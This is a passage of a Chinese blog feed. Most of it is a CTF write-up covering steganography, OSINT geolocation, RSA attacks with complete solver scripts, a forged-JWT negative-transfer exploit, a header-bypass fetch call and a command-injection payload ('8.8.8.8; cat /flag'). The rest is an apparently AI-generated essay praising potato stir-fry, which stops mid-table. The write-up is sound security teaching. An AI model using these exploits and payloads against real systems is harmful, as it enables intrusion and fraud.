+&lt;p&gt;本题的线索指向一种名为“兽言兽语”的自定义编码。利用在线转换工具，将密文还原后得到一个网盘地址。该地址指向的资源是一张图片，但其文件头表明它实际上是一个RAR压缩档案。通过修正文件后缀名并进行解压，即可获得最终的Flag。&lt;/p&gt;
+&lt;h4&gt;&lt;strong&gt;3. 奇思妙想聪明的小羊：Git的时间漫游&lt;/strong&gt;&lt;/h4&gt;
+&lt;p&gt;此挑战呈现为一个伪装成RAR压缩包的Git版本控制仓库。分析其内部文件结构后，可以发现&lt;code&gt;.git&lt;/code&gt;目录，并进一步检查提交历史。&lt;code&gt;COMMIT&lt;/code&gt;文件的日志揭示了关键操作：“Remove Flag”，这表明Flag曾被提交后又遭删除。通过编写脚本追溯并还原Git的操作记录，可以重现版本变更前的状态。目标Flag被封存在ID为&lt;code&gt;c93c527f9a5fff8040ea4c8882d7583e10749ddf&lt;/code&gt;的commit对象中，解析此哈希值指向的内容即可揭示秘密。&lt;/p&gt;
+&lt;h4&gt;&lt;strong&gt;4. 来自中世纪的宝藏：多重隐写术&lt;/strong&gt;&lt;/h4&gt;
+&lt;p&gt;此题是一个多层嵌套的隐写挑战。首先，在给定的Word文档中，通过全选文本并统一修改字体颜色，可以发现被隐藏的解密密钥。随后，将文档后缀名更改为&lt;code&gt;.rar&lt;/code&gt;并解压，暴露出其内部文件结构，其中包含一张被隐藏的图片。利用&lt;code&gt;steghide&lt;/code&gt;工具，以上一步获得的密钥来提取图片中隐藏的数据，得到一串Base64编码的字符串。经过Base64解码和随后的ROT13位移密码转换，最终还原出正确的Flag。&lt;/p&gt;
+&lt;h4&gt;&lt;strong&gt;5. ctf怎么能少得了图寻呢&lt;/strong&gt;&lt;/h4&gt;
+&lt;p&gt;这是一个分为两部分的地理定位挑战（OSINT）。&lt;/p&gt;
+&lt;ol&gt;
+&lt;li&gt;
+&lt;p&gt;&lt;strong&gt;又见猎户座&lt;/strong&gt;：利用星空分析工具（如&lt;code&gt;https://bengbuguards.github.io/StarLocator/&lt;/code&gt;）对图片进行分析，可以确定星座为猎户座，拍摄日期大约在12月14日。根据星体位置反推出拍摄地点的纬度约为北纬32度。结合第二张图的城市景观（地形平坦、经济繁荣），推断出这是一个沿海发达城市。在北纬32度附近进行地理排查，最终锁定目标城市为宁波。&lt;/p&gt;
+&lt;/li&gt;
+&lt;li&gt;
+&lt;p&gt;&lt;strong&gt;经典飞机照&lt;/strong&gt;：基于第一题的结论，假设这是一趟从宁波飞往沈阳的航班。通过航路规划网站（如Simbrief）查询该航线，发现大部分航程在海上，仅有一小段经过陆地。沿着这段陆上航线，在卫星地图上进行比对，可以识别出图片中标志性的环形地标是上海的滴水湖。&lt;/p&gt;
+&lt;/li&gt;
+&lt;/ol&gt;
+&lt;h4&gt;&lt;strong&gt;6. Pyyyyyyyyyyyyyyyyyyyython：代码迷宫&lt;/strong&gt;&lt;/h4&gt;
+&lt;p&gt;此题提供了一段复杂的Python代码。解决方案是将其在集成开发环境（IDE）如PyCharm中执行，通过调试和运行，让代码逻辑自然走到终点，从而输出Flag。&lt;/p&gt;
+&lt;h4&gt;&lt;strong&gt;7. 保护超级地球：密码学的攻防战&lt;/strong&gt;&lt;/h4&gt;
+&lt;p&gt;这是一个分为三部分的密码学系列挑战。&lt;/p&gt;
+&lt;ol&gt;
+&lt;li&gt;
+&lt;p&gt;&lt;strong&gt;来自英仙座的怪兽 (第一部分)&lt;/strong&gt;：一个基础的数学问题。题目给出了一个大数，它是原始密码的5次方。通过对其进行开5次方根运算，即可得到原始密码。&lt;/p&gt;
+&lt;/li&gt;
+&lt;li&gt;
+&lt;p&gt;&lt;strong&gt;来自英仙座的怪兽 (第二部分)&lt;/strong&gt;：一个简化的RSA加密问题，其核心在于在已知大素数&lt;code&gt;p&lt;/code&gt;的情况下求解。解密的关键是计算私钥&lt;code&gt;d&lt;/code&gt;。由于模数是素数&lt;code&gt;p&lt;/code&gt;，欧拉函数&lt;code&gt;φ(p)&lt;/code&gt;的计算简化为&lt;code&gt;p - 1&lt;/code&gt;。随后，通过计算公钥&lt;code&gt;e&lt;/code&gt;关于&lt;code&gt;φ(p)&lt;/code&gt;的模逆元即可获得&lt;code&gt;d&lt;/code&gt;。最终，通过公式 &lt;code&gt;m = c^d mod p&lt;/code&gt; 解出明文。&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;def crack_rsa_password():
+    # 给定的大素数p
+    p = 159338638036825583034451971187355002308479829829881497413239527748436936133038906684521225569411512469943216402082547374388219396981684517042610419708801760299404363479526922909103509445042909622268513612272400652236252301273504560541054904989249711528241657374359612341793425094720607241727768557796171601457
+
+    # 加密结果c
+    c = 134607764658196959396093424455659177229118074205402661224653447585839278937030548118594369016812352265467459580345146349163076908967098242410566308099967564342387918280148766936917289194194484009772390076811558901153240498471347872024960981669901121397753541107045703190542736798219740398641842260929770232482
+
+    # 公钥指数e（标准RSA常用值）
+    e = 65537
+
+    print(&quot;开始破解密码...&quot;)
+    print(f&quot;素数p长度: {len(str(p))} 位&quot;)
+    print(f&quot;加密结果c长度: {len(str(c))} 位&quot;)
+    print(f&quot;公钥指数e: {e}&quot;)
+
+    # 计算欧拉函数φ(p) = p - 1（因为p是素数）
+    phi_p = p - 1
+    print(f&quot;\n计算φ(p) = p - 1...&quot;)
+
+    # 计算私钥d，满足 e * d ≡ 1 (mod φ(p))
+    # 使用扩展欧几里得算法或Python内置的pow函数
+    print(&quot;计算私钥d...&quot;)
+    d = pow(e, -1, phi_p)
+    print(f&quot;私钥d计算完成（前20位）: {str(d)[:20]}...&quot;)
+
+    # 解密：计算 m = c^d mod p
+    print(&quot;\n开始解密...&quot;)
+    password = pow(c, d, p)
+    print(f&quot;解密完成！&quot;)
+
+    # 尝试将数字转换为可读格式
+    print(&quot;\n=== 破解结果 ===&quot;)
+    print(f&quot;数字形式的密码: {password}&quot;)
+
+    # 尝试将数字转换为文本（假设是ASCII编码）
+    try:
+        # 转换为十六进制
+        hex_password = hex(password)[2:]
+        # 确保十六进制字符串长度为偶数
+        if len(hex_password) % 2 != 0:
+            hex_password = &apos;0&apos; + hex_password
+        # 转换为字节
+        bytes_password = bytes.fromhex(hex_password)
+        # 尝试解码为字符串
+        text_password = bytes_password.decode(&apos;utf-8&apos;, errors=&apos;ignore&apos;)
+        if text_password.isprintable() and text_password:
+            print(f&quot;文本形式的密码: {text_password}&quot;)
+    except:
+        print(&quot;无法转换为文本格式，密码可能就是数字本身&quot;)
+
+    # 验证解密结果
+    print(&quot;\n验证解密结果...&quot;)
+    verify = pow(password, e, p)
+    if verify == c:
+        print(&quot;✓ 验证成功！解密结果正确。&quot;)
+    else:
+        print(&quot;✗ 验证失败！解密结果可能有误。&quot;)
+
+    return password
+
+
+# 执行破解
+if __name__ == &quot;__main__&quot;:
+    result = crack_rsa_password()
+    print(f&quot;\n最终密码: {result}&quot;)
+&lt;/code&gt;&lt;/pre&gt;
+&lt;/li&gt;
+&lt;li&gt;
+&lt;p&gt;&lt;strong&gt;怪兽的最后反攻 (第三部分)&lt;/strong&gt;：这是一个标准的RSA挑战，但由于提供了其中一个素数因子&lt;code&gt;p&lt;/code&gt;，难度大为降低。另一个素数因子&lt;code&gt;q&lt;/code&gt;可通过&lt;code&gt;q = n // p&lt;/code&gt;计算得出。有了&lt;code&gt;p&lt;/code&gt;和&lt;code&gt;q&lt;/code&gt;，便可计算出欧拉函数&lt;code&gt;φ(n) = (p - 1) * (q - 1)&lt;/code&gt;，进而求出私钥&lt;code&gt;d&lt;/code&gt;。最终，通过 &lt;code&gt;m = c^d mod n&lt;/code&gt; 解密出原始信息。&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;def crack_rsa_with_two_primes():
+    # 给定的参数
+    n = 88111285618281188800567378681709695070557835555801763927147007279053269804905029551460530045020013484939011798711578751601525617747572785106366821940916557120546462816901867976706248727616065156709234120760061933770985142022659836107898138023869608920378216729662087387588212234579240554522894517480496156219
+
+    p = 10654941500103878218268638691806740649404619000789974929656366124581441136190165656532436756833467360332923310352328532863640261099117929106235877338134889
+
+    c = 72958017365770814638036797794134955078256558724424697482181677881252308395652345915572436415041602572445828890833562918062044382497944805006155421545913565194062008295329467273304489808333325205742705233475212012394471634052980130936526834515660861135653044353872548564640363065662827538988538301737919144977
+
+    e = 65537  # 标准RSA公钥指数
+
+    print(&quot;开始破解RSA密码...&quot;)
+    print(f&quot;n的长度: {len(str(n))} 位&quot;)
+    print(f&quot;已知素数p的长度: {len(str(p))} 位&quot;)
+    print(f&quot;公钥指数e: {e}&quot;)
+
+    # 步骤1: 计算另一个素数q
+    print(&quot;\n步骤1: 计算另一个素数q = n / p&quot;)
+    q = n // p
+    print(f&quot;q = {q}&quot;)
+
+    # 验证p * q = n
+    if p * q == n:
+        print(&quot;✓ 验证成功: p * q = n&quot;)
+    else:
+        print(&quot;✗ 验证失败: p * q ≠ n&quot;)
+        return None
+
+    # 步骤2: 计算欧拉函数φ(n)
+    print(&quot;\n步骤2: 计算欧拉函数φ(n) = (p-1) * (q-1)&quot;)
+    phi_n = (p - 1) * (q - 1)
+    print(f&quot;φ(n)计算完成&quot;)
+
+    # 步骤3: 计算私钥d
+    print(&quot;\n步骤3: 计算私钥d，满足 e * d ≡ 1 (mod φ(n))&quot;)
+    d = pow(e, -1, phi_n)
+    print(f&quot;私钥d计算完成（前20位）: {str(d)[:20]}...&quot;)
+
+    # 步骤4: 解密
+    print(&quot;\n步骤4: 解密密码 = c^d mod n&quot;)
+    password = pow(c, d, n)
+    print(f&quot;解密完成！&quot;)
+
+    # 显示结果
+    print(&quot;\n&quot; + &quot;=&quot; * 50)
+    print(&quot;=== 破解结果 ===&quot;)
+    print(&quot;=&quot; * 50)
+    print(f&quot;数字形式的密码: {password}&quot;)
+
+    # 尝试将数字转换为文本
+    try:
+        # 转换为十六进制
+        hex_password = hex(password)[2:]
+        if len(hex_password) % 2 != 0:
+            hex_password = &apos;0&apos; + hex_password
+
+        # 转换为字节并解码
+        bytes_password = bytes.fromhex(hex_password)
+        text_password = bytes_password.decode(&apos;utf-8&apos;, errors=&apos;ignore&apos;)
+
+        if text_password.isprintable() and text_password:
+            print(f&quot;文本形式的密码: {text_password}&quot;)
+    except:
+        print(&quot;密码是纯数字形式&quot;)
+
+    # 验证解密结果
+    print(&quot;\n验证解密结果...&quot;)
+    verify = pow(password, e, n)
+    if verify == c:
+        print(&quot;✓ 验证成功！解密结果正确。&quot;)
+        print(&quot;\n外星怪兽的防御被成功破解！&quot;)
+        print(&quot;提示：泄露其中一个素数p是致命的错误，因为可以轻松计算出q = n/p&quot;)
+    else:
+        print(&quot;✗ 验证失败！&quot;)
+
+    return password
+
+
+# 执行破解
+if __name__ == &quot;__main__&quot;:
+    result = crack_rsa_with_two_primes()
+    print(f&quot;\n最终密码: {result}&quot;)
+&lt;/code&gt;&lt;/pre&gt;
+&lt;/li&gt;
+&lt;li&gt;
+&lt;p&gt;&lt;strong&gt;怪兽的最后反攻 (最终部分)&lt;/strong&gt;: 此题为RSA共模攻击的典型应用。同一明文&lt;code&gt;m&lt;/code&gt;被相同的模数&lt;code&gt;n&lt;/code&gt;和两个不同的公钥指数&lt;code&gt;e1&lt;/code&gt;、&lt;code&gt;e2&lt;/code&gt;加密。若&lt;code&gt;e1&lt;/code&gt;和&lt;code&gt;e2&lt;/code&gt;互质，可通过扩展欧几里得算法找到系数&lt;code&gt;s&lt;/code&gt;和&lt;code&gt;t&lt;/code&gt;，满足&lt;code&gt;s*e1 + t*e2 = 1&lt;/code&gt;。明文&lt;code&gt;m&lt;/code&gt;即可通过 &lt;code&gt;m = (c1^s * c2^t) mod n&lt;/code&gt; 计算得出。&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;#!/usr/bin/env python3
+# -*- coding: utf-8 -*-
+
+def extended_gcd(a, b):
+    &quot;&quot;&quot;扩展欧几里得算法，返回gcd(a,b)以及系数x,y使得ax + by = gcd(a,b)&quot;&quot;&quot;
+    if b == 0:
+        return a, 1, 0
+    else:
+        gcd, x1, y1 = extended_gcd(b, a % b)
+        x = y1
+        y = x1 - (a // b) * y1
+        return gcd, x, y
+
+
+def mod_inverse(a, m):
+    &quot;&quot;&quot;计算a在模m下的逆元&quot;&quot;&quot;
+    gcd, x, _ = extended_gcd(a, m)
+    if gcd != 1:
+        raise Exception(&apos;模逆元不存在&apos;)
+    return (x % m + m) % m
+
+
+def common_modulus_attack(n, e1, e2, c1, c2):
+    &quot;&quot;&quot;
+    RSA共模攻击
+    当同一消息m用相同模数n但不同指数e1、e2加密时：
+    c1 = m^e1 mod n
+    c2 = m^e2 mod n
+
+    如果gcd(e1, e2) = 1，可以通过扩展欧几里得算法找到s和t
+    使得 s*e1 + t*e2 = 1
+    那么 m = (c1^s * c2^t) mod n
+    &quot;&quot;&quot;
+    # 使用扩展欧几里得算法
+    gcd, s, t = extended_gcd(e1, e2)
+
+    print(f&quot;gcd(e1, e2) = {gcd}&quot;)
+    print(f&quot;找到系数: {s}*{e1} + {t}*{e2} = {gcd}&quot;)
+
+    if gcd != 1:
+        raise Exception(&quot;e1和e2不互质，无法使用此方法！&quot;)
+
+    # 计算 m = (c1^s * c2^t) mod n
+    # 注意：如果s或t是负数，需要使用模逆元
+
+    if s &amp;lt; 0:
+        # c1^s = (c1^(-1))^|s|
+        c1 = mod_inverse(c1, n)
+        s = -s
+
+    if t &amp;lt; 0:
+        # c2^t = (c2^(-1))^|t|
+        c2 = mod_inverse(c2, n)
+        t = -t
+
+    # 计算结果
+    m = (pow(c1, s, n) * pow(c2, t, n)) % n
+
+    return m
+
+
+# 题目给定的参数
+n = 136397035084401288743081144812293215255520019556848382003825058734775831352149674405142753618183689157049774279117742260579239879247205114436694751502823871758786614523070746743315452728247357975638898766979834902191608775893974887732288653684791063313251087622202666297677482644383952205939097706656775067523
+e1 = 65537
+e2 = 114514
+c1 = 121252670694842574722522642599283078998112381334089098748977650013180437774770152295946630499106935755786560948777457155606729108459862537611520409473061563946247769491017580761674217154293565799438719285253473127527393835775236480806972564771774395876673116277841718220070792089502387697282438246661597392161
+c2 = 8526998841671502412439491429984928417486349337252616407579263589937765011496847416484723257600986433827205174828043015761150967749089973974722428455802340805454961426425258608778707064088307600772313086663773885622160642452338851413409624816591341517475833620289355364657346550762977461497973388252307537763
+
+print(&quot;=&quot; * 70)
+print(&quot;开始破解RSA共模攻击...&quot;)
+print(&quot;=&quot; * 70)
+
+# 执行共模攻击
+m = common_modulus_attack(n, e1, e2, c1, c2)
+
+print(f&quot;\n解密得到的数字: {m}&quot;)
+
+# 尝试将数字转换为字符串
+try:
+    # 将整数转换为字节
+    message_bytes = m.to_bytes((m.bit_length() + 7) // 8, byteorder=&apos;big&apos;)
+    # 尝试解码为UTF-8
+    message = message_bytes.decode(&apos;utf-8&apos;, errors=&apos;ignore&apos;)
+    print(f&quot;解密得到的密码: {message}&quot;)
+except:
+    # 如果无法解码，尝试其他方法
+    try:
+        message = bytes.fromhex(hex(m)[2:]).decode(&apos;utf-8&apos;, errors=&apos;ignore&apos;)
+        print(f&quot;解密得到的密码: {message}&quot;)
+    except:
+        print(f&quot;无法直接转换为文本，原始数字: {m}&quot;)
+
+print(&quot;=&quot; * 70)
+print(&quot;破解完成！&quot;)
+print(&quot;=&quot; * 70)
+&lt;/code&gt;&lt;/pre&gt;
+&lt;/li&gt;
+&lt;/ol&gt;
+&lt;h4&gt;&lt;strong&gt;8. 签到（web）：前端的蛛丝马迹&lt;/strong&gt;&lt;/h4&gt;
+&lt;p&gt;此题需要多步前端侦察。首先，通过在URL后添加 &lt;code&gt;/flag2.txt&lt;/code&gt; 路径访问，可以获得初步提示。随后，使用浏览器开发者工具（F12）检查应用的Cookie，发现了进一步的线索。最终的Flag片段隐藏在网络请求的响应头中，需将其与之前获得的信息拼接，构成完整答案。&lt;/p&gt;
+&lt;h4&gt;&lt;strong&gt;9. 校园福利中心：API的权限游戏&lt;/strong&gt;&lt;/h4&gt;
+&lt;p&gt;本题的突破口在于分析前端JavaScript代码，发现了一个目标API端点 &lt;code&gt;/api/flag&lt;/code&gt;。直接访问该接口会被拒绝。然而，代码逻辑显示，若请求头中包含一个自定义字段 &lt;code&gt;X-Can-View: yes&lt;/code&gt;，服务器便会返回Flag。通过在浏览器控制台中执行&lt;code&gt;fetch&lt;/code&gt;请求，并附带此特殊头部，即可在返回的JSON数据中获取Flag。&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;fetch(&quot;/api/flag&quot;, {
+    headers: {&quot;X-Can-View&quot;: &quot;yes&quot;}
+}).then(r =&amp;gt; r.json()).then(console.log)
+&lt;/code&gt;&lt;/pre&gt;
+&lt;h4&gt;&lt;strong&gt;10. 简易签名的VIP计划：JWT的逻辑缺陷&lt;/strong&gt;&lt;/h4&gt;
+&lt;p&gt;此题利用了应用JWT实现中的一个逻辑漏洞。前端代码中暴露的JWT生成逻辑存在缺陷，允许攻击者伪造token。通过构造一个转账给自己负数金额（从而等效于增加余额）的payload，并用此payload生成伪造的JWT，然后向 &lt;code&gt;/api/transfer&lt;/code&gt; 端点发起请求。当账户余额达到特定阈值后，系统奖励机制被触发，返回Flag。&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;async function exploit() {
+    const transferPayload = {
+        username: currentUser,
+        to: currentUser,
+        amount: -100000000000,
+        iat: Math.floor(Date.now() / 1000),
+        action: &apos;transfer&apos;
+    };
+    const exploitToken = await generateJWT(transferPayload);
+
+    const response = await fetch(&apos;/api/transfer&apos;, {
+        method: &apos;POST&apos;,
+        headers: {
+            &apos;Content-Type&apos;: &apos;application/json&apos;,
+            &apos;Authorization&apos;: `Bearer ${exploitToken}`
+        },
+        body: JSON.stringify({
+            from: currentUser,
+            to: currentUser,
+            amount: -100000000000
+        })
+    });
+
+    const data = await response.json();
+    console.log(data);
+    if (data.success) {
+        console.log(&apos;攻击成功！新的余额：&apos;, data.newBalance);
+        // 然后检查奖励
+        checkForReward();
+    } else {
+        console.log(&apos;攻击失败：&apos;, data.message);
+    }
+}
+
+exploit();
+&lt;/code&gt;&lt;/pre&gt;
+&lt;h4&gt;&lt;strong&gt;11. 神秘黑客的挑衅：网络侦察与注入&lt;/strong&gt;&lt;/h4&gt;
+&lt;ol&gt;
+&lt;li&gt;
+&lt;p&gt;&lt;strong&gt;公开的秘密&lt;/strong&gt;：一个DNS侦察任务。Flag被隐藏在题目所提供域名的&lt;code&gt;TXT&lt;/code&gt;记录中，通过&lt;code&gt;dig&lt;/code&gt;或&lt;code&gt;nslookup&lt;/code&gt;等工具查询即可获得。&lt;/p&gt;
+&lt;/li&gt;
+&lt;li&gt;
+&lt;p&gt;&lt;strong&gt;扭曲的镜像&lt;/strong&gt;：一个经典的命令注入漏洞。应用的诊断功能未能有效净化用户输入，允许通过&lt;code&gt;;&lt;/code&gt;等字符进行命令拼接。构造 &lt;code&gt;8.8.8.8; cat /flag&lt;/code&gt; 这样的payload，即可在服务器上执行任意命令并读取Flag文件。&lt;/p&gt;
+&lt;/li&gt;
+&lt;/ol&gt;
+&lt;h4&gt;&lt;strong&gt;12. 逆流：数据迷踪&lt;/strong&gt;&lt;/h4&gt;
+&lt;ol&gt;
+&lt;li&gt;&lt;strong&gt;第一次接触：咖啡店的暗号&lt;/strong&gt;：此题提供了一个Python的pickle序列化文件 (&lt;code&gt;.pkl&lt;/code&gt;)。直接加载会因缺少原始类定义而报错。通过在加载脚本中定义一个同名的空类，可以绕过此限制并成功反序列化对象。然而，直接打印对象仅显示内存地址。解题的关键在于打印对象的 &lt;code&gt;__dict__&lt;/code&gt; 属性，它会以字典形式揭示对象内部存储的所有数据。Flag以一种视觉化的方式隐藏在这些数据中，需要仔细观察其结构和内容才能发现。&lt;pre&gt;&lt;code&gt;import pickle
+import pandas as pd
+
+# 文件名是 contact.pkl
+file_path = &apos;contact.pkl&apos;
+
+# 使用 &apos;rb&apos; 模式（读取二进制文件）打开文件
+# 然后使用 pickle.load() 来反序列化对象
+with open(file_path, &apos;rb&apos;) as f:
+    data = pickle.load(f)
+
+# 直接打印这个加载出来的对象
+print(data)
+&lt;/code&gt;&lt;/pre&gt;
+&lt;/li&gt;
+&lt;/ol&gt;
+</content:encoded></item><item><title>土豆炒肉和青椒炒肉</title><link>https://blog.gonelove.de/posts/%E5%9C%9F%E8%B1%86%E7%82%92%E8%82%89%E5%92%8C%E9%9D%92%E6%A4%92%E7%82%92%E8%82%89/</link><guid isPermaLink="true">https://blog.gonelove.de/posts/%E5%9C%9F%E8%B1%86%E7%82%92%E8%82%89%E5%92%8C%E9%9D%92%E6%A4%92%E7%82%92%E8%82%89/</guid><description>A recipe for cooking potato and pepperoni</description><pubDate>Wed, 15 Oct 2025 00:00:00 GMT</pubDate><content:encoded>&lt;p&gt;好的，请看这篇更为详尽深入的论文版本。它将从多个维度，以更丰富的细节和更严谨的逻辑，来论证为何土豆炒肉是比青椒炒肉更胜一筹的家常菜肴。&lt;/p&gt;
+&lt;hr /&gt;
+&lt;h1&gt;论土豆炒肉对青椒炒肉的压倒性优势：一场关于口感、风味与灵魂慰藉的深度对决&lt;/h1&gt;
+&lt;p&gt;在中华美食的浩瀚星河中，家常小炒以其亲切、质朴的魅力，构筑了我们日常饮食的基石。其中，青椒炒肉与土豆炒肉，作为两道普及度极高、拥趸无数的国民菜肴，时常被并置于餐桌上，引发着一场无声的味蕾较量。青椒炒肉以其鲜明的色彩与爽脆的口感，带来的是一种直接而充满活力的瞬间冲击；而土豆炒肉则以其温润的性格与丰富的层次，提供了一种深邃且回味悠长的醇厚体验。尽管两者各具千秋，但本文旨在通过对菜肴的口感复杂度、风味协同性、烹饪可塑性以及最终所能带来的情感满足感进行系统性、多层次的深度剖析，从而得出并捍卫一个明确的结论：&lt;strong&gt;土豆炒肉，凭借其近乎完美的综合表现，无疑是这场对决中更卓越、更具灵魂深度的一方。&lt;/strong&gt;&lt;/p&gt;
+&lt;hr /&gt;
+&lt;h2&gt;第一章：瞬间的惊艳——青椒炒肉的魅力及其固有的局限性&lt;/h2&gt;
+&lt;p&gt;不可否认，青椒炒肉是一道成功的菜肴。它的魅力直接而坦率，几乎在入口的瞬间就能征服一部分食客。&lt;/p&gt;
+&lt;ul&gt;
+&lt;li&gt;
+&lt;p&gt;&lt;strong&gt;感官的直接冲击&lt;/strong&gt;：首先是视觉上的。翠绿的青椒与酱色的肉片相映成趣，色彩对比鲜明，极具食欲诱惑力。其次是口感上的标志性特征——“脆”。当牙齿破开青椒的表皮，那种清脆的“咔嚓”声，伴随着微甜带涩的汁水迸发，与滑嫩的肉片形成强烈而有趣的对比。这种口感上的反差，是青椒炒肉最核心的记忆点，尤其在食欲不振的季节，能起到振奋味蕾的奇效。&lt;/p&gt;
+&lt;/li&gt;
+&lt;li&gt;
+&lt;p&gt;&lt;strong&gt;风味的鲜明个性&lt;/strong&gt;：青椒自带一种强烈的、略带辛辣的植物清香。这种独特的“椒味”为整道菜注入了鲜明的个性，能够有效地中和肉类的油腻感，使得整体风味趋于清新。对于其爱好者而言，这种味道是整道菜的灵魂，是区别于其他所有小炒的关键所在。&lt;/p&gt;
+&lt;/li&gt;
+&lt;/ul&gt;
+&lt;p&gt;然而，青椒炒肉的优点，恰恰也构成了它难以逾越的“天花板”。它的魅力在于其鲜明的个性，而其局限性也在于这份过于鲜明的个性。&lt;/p&gt;
+&lt;ol&gt;
+&lt;li&gt;
+&lt;p&gt;&lt;strong&gt;口感的单一性&lt;/strong&gt;：从第一口到最后一口，青椒所能提供的口感体验始终是“脆”。这种缺乏变化的体验，初尝时或许惊艳，但随着品尝的深入，容易产生味觉上的疲劳。它缺少递进与转折，是一种线性的、二维的口感。&lt;/p&gt;
+&lt;/li&gt;
+&lt;li&gt;
+&lt;p&gt;&lt;strong&gt;风味的排他性&lt;/strong&gt;：青椒独特的风味是一把双刃剑。它在提供清爽感的同时，也常常会“喧宾夺主”，在一定程度上遮蔽了猪肉本身经过烹饪后应有的醇香和酱料赋予的复合咸鲜。肉香与椒香往往是并行的，而非水乳交融，这使得风味的融合度大打折扣。&lt;/p&gt;
+&lt;/li&gt;
+&lt;li&gt;
+&lt;p&gt;&lt;strong&gt;对食材状态的苛刻要求&lt;/strong&gt;：青椒一旦火候稍过，便会失去其赖以生存的爽脆口感，变得软烂，风味也大打折扣。这要求烹饪者对火候有精准的把控，容错率相对较低。&lt;/p&gt;
+&lt;/li&gt;
+&lt;/ol&gt;
+&lt;h2&gt;第二章：醇厚的史诗——土豆炒肉在多维度上的全面超越&lt;/h2&gt;
+&lt;p&gt;与青椒的“锋芒毕露”形成鲜明对比，土豆炒肉展现的是一种内敛、包容且富有深度的烹饪哲学。它将土豆这一平凡食材的潜力挖掘到了极致，从而构建了一场味觉的史诗。&lt;/p&gt;
+&lt;ul&gt;
+&lt;li&gt;
+&lt;p&gt;&lt;strong&gt;口感复杂度的艺术——从二维到三维的跃升&lt;/strong&gt;：土豆的可塑性是其战胜青椒的关键武器。它打破了单一的口感桎梏，为食客呈现了一个立体的、多层次的口内体验。&lt;/p&gt;
+&lt;ul&gt;
+&lt;li&gt;&lt;strong&gt;清脆的极致&lt;/strong&gt;：通过精湛的刀工切成细丝，并在烹饪前用清水反复淘洗，去除表面多余的淀粉，再用旺火快炒，可以得到爽脆程度丝毫不亚于甚至超越青椒的醋溜土豆丝或清炒土豆丝。这证明了土豆在“脆”这一维度上，完全有能力与青椒分庭抗礼。&lt;/li&gt;
+&lt;li&gt;&lt;strong&gt;软糯的巅峰&lt;/strong&gt;：将土豆切成稍厚的片状或滚刀块，延长烹饪时间，土豆的内部结构会发生改变，淀粉糊化，呈现出沙、绵、糯的迷人质感。这种入口即化的温柔，是青椒无论如何也无法模仿的。&lt;/li&gt;
+&lt;li&gt;&lt;strong&gt;黄金的协奏&lt;/strong&gt;：最经典的土豆炒肉片，恰恰是这两种口感的完美结合。土豆片经过煸炒，边缘会带有微微的焦香和韧性，而内芯则依然保持着沙糯。当一片兼具微焦、软韧、沙糯三种口感的土豆，与滑嫩的肉片一同入口时，一场复杂的味觉交响乐便在口腔中奏响。这是一种从二维平面到三维空间的口感升维。&lt;/li&gt;
+&lt;/ul&gt;
+&lt;/li&gt;
+&lt;li&gt;
+&lt;p&gt;&lt;strong&gt;风味协同性的完美典范——从“并存”到“融合”&lt;/strong&gt;：如果说青椒与肉是风味上的“盟友”，那么土豆与肉则是“灵魂伴侣”。&lt;/p&gt;
+&lt;ul&gt;
+&lt;li&gt;&lt;strong&gt;味道的忠实载体&lt;/strong&gt;：土豆本身味道温和、内敛，这使其成为味道的绝佳载体。它不会像青椒那样试图主导味觉，而是像一块海绵，忠实地、完全地吸收肉汁、酱油、蒜香等所有复合的鲜美风味。每一片土豆都浸满了整道菜的精华。&lt;/li&gt;
+&lt;li&gt;&lt;strong&gt;天然的芡汁艺术家&lt;/strong&gt;：这是土豆炒肉的“神来之笔”。在烹饪过程中，土豆表层受热析出的少量淀粉，会自然地融入到汤汁中，起到一种“自勾芡”的效果。这层薄薄的、由淀粉转化而来的芡汁，使得汤汁变得浓郁、明亮，能够完美地包裹在每一片肉和土豆上。这种“挂汁”能力是表皮光滑的青椒所望尘莫及的。它使得菜肴的整体感更强，风味更加浑然一体。&lt;/li&gt;
+&lt;/ul&gt;
+&lt;/li&gt;
+&lt;li&gt;
+&lt;p&gt;&lt;strong&gt;无可比拟的满足感——“米饭杀手”的终极奥义&lt;/strong&gt;：一道家常菜的最高评价，往往是“下饭”。在这一点上，土豆炒肉拥有无可争议的王者地位。富含碳水化合物的土豆，在吸饱了咸鲜的肉汁后，与同样是碳水化合物的米饭相遇，会产生一种1+1&amp;gt;2的化学反应。那种软糯的土豆碾碎后与米饭拌在一起的醇厚口感，是根植于我们饮食文化基因深处的、最原始、最直接的幸福感和满足感。它不仅填饱了胃，更慰藉了灵魂。&lt;/p&gt;
+&lt;/li&gt;
+&lt;/ul&gt;
+&lt;h2&gt;第三章：结论——一场没有悬念的胜利&lt;/h2&gt;
+&lt;p&gt;通过上述分析，我们可以清晰地看到，尽管青椒炒肉能在第一时间带来感官上的愉悦，但这种愉悦较为表层且单一。而土豆炒肉所提供的，则是一场更为丰富、深刻且持久的美食体验。&lt;/p&gt;
+&lt;table&gt;
+&lt;thead&gt;
+&lt;tr&gt;
+&lt;th&gt;&lt;strong&gt;对比维度&lt;/strong&gt;&lt;/th&gt;
+&lt;th&gt;&lt;strong&gt;青椒炒肉&lt;/strong&gt;&lt;/th&gt;
+&lt;th&gt;&lt;strong&gt;土豆炒肉&lt;/strong&gt;&lt;/th&gt;
+&lt;th&gt;&lt;strong&gt;结论&lt;/strong&gt;&lt;/th&gt;
+&lt;/tr&gt;
+&lt;/thead&gt;
+&lt;tbody&gt;
+&lt;tr&gt;
+&lt;td&gt;&lt;strong&gt;口感层次&lt;/strong&gt;&lt;/td&gt;
+&lt;td&gt;相对单一的清脆，呈线性体验&lt;/td&gt;
+&lt;td&gt;可脆可糯，可焦可沙，层次丰富，呈立体体验&lt;/td&gt;
+&lt;td&gt;&lt;strong&gt;土豆炒肉压倒性胜出&lt;/strong&gt;&lt;/td&gt;
+&lt;/tr&gt;
+&lt;tr&gt;
+&lt;td&gt;&lt;strong&gt;风味融合度&lt;/strong&gt;&lt;/td&gt;
+&lt;td&gt;风味并存，青椒个性较强，易“抢味”&lt;/td&gt;
+&lt;td&gt;风味完美融合，土豆衬托并吸收所有味道&lt;/td&gt;
+&lt;td&gt;&lt;strong&gt;土豆炒肉压倒性胜出&lt;/strong&gt;&lt;/td&gt;
+&lt;/tr&gt;
+&lt;tr&gt;
+&lt;td&gt;&lt;strong&gt;烹饪技法与呈现&lt;/strong&gt;&lt;/td&gt;
